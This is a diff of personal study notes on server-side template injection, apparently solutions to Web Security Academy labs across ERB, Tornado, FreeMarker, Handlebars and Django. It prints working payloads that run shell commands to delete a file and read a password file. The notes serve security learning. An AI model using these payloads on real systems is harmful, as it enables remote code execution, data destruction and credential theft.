@@ -1,3 +1,6 @@
+# SSTI
+Similar as `XSS`, find somewhere where user's input is reflected.
+
 ## ERB Template - Ruby
 | Template Syntax | URL Encoding |
 | --- | --- |
@@ -5,7 +8,7 @@
 | `=` | `%3d` |
 | `<%=` | `<%25%3d` |
 
-### Lab 1. Using ERB template, delete file `morale.txt` from Carlos' home folder
+## Lab 1: Using ERB template, delete file `morale.txt` from Carlos' home folder
 
 ```
 <%= system("rm /home/carlos/morale.txt") %> 
@@ -17,7 +20,7 @@ Attack: Use `+` to join strings
 
 
 ## Tornado Template - Python
-### Lab 2. Using Tornado, delete file `morale.txt` from Carlos' home folder
+## Lab 2: Using Tornado, delete file `morale.txt` from Carlos' home folder
 Using `POST` call to update `blog-post-author-display` parameter:
 ```
 blog-post-author-display=user.name}}{{7*7}}
@@ -33,7 +36,7 @@ blog-post-author-display=user.name}}{%+import+os+%}{{os.system('rm+/home/carlos/
 ```
 
 ## FreeMarker - Java
-### Lab 3. Discover which template engine is and delete file `morale.txt` from Carlos' home folder
+## Lab 3: Discover which template engine is and delete file `morale.txt` from Carlos' home folder
 Attack:
 ```
 <#assign ex="freemarker.template.utility.Execute"?new()> ${ ex("rm /home/carlos/morale.txt") }
@@ -41,7 +44,7 @@ Attack:
 >[!WARNING]Outdated now
 
 ## Handlebars - NodeJS
-### Lab 4. Discover which template engine is and delete file `morale.txt` from Carlos' home folder
+## Lab 4: Discover which template engine is and delete file `morale.txt` from Carlos' home folder
 Solution: Modify this exploit so that it calls require `"child_process").exec("rm /home/carlos/morale.txt")` as follows
 ```
 wrtz{{#with "s" as |string|}}
@@ -70,7 +73,7 @@ https://0ae400e803954a6a80c4da03003b00e9.web-security-academy.net/?message=foo%7
 ```
 
 ## Django - Python
-### Lab 5. Discover which template engine is and delete file `morale.txt` from Carlos' home folder
+## Lab 5. Discover which template engine is and delete file `morale.txt` from Carlos' home folder
 Step 1. Identify Server
 ```
 {{ 7+7 }}
@@ -95,7 +98,7 @@ Step 4. DTE has object such as `{{ request }}`, `{{ settings }}`. Try:
 ```
 
 ## FreeMarker - Java
-### Lab 6. Discover which template engine is and read file `my_password.txt` from Carlos' home folder
+## Lab 6. Discover which template engine is and read file `my_password.txt` from Carlos' home folder
 Attack:
 ```
 ${product.getClass().getProtectionDomain().getCodeSource().getLocation().toURI().resolve('/home/carlos/my_password.txt').toURL().openStream().readAllBytes()?join(" ")}
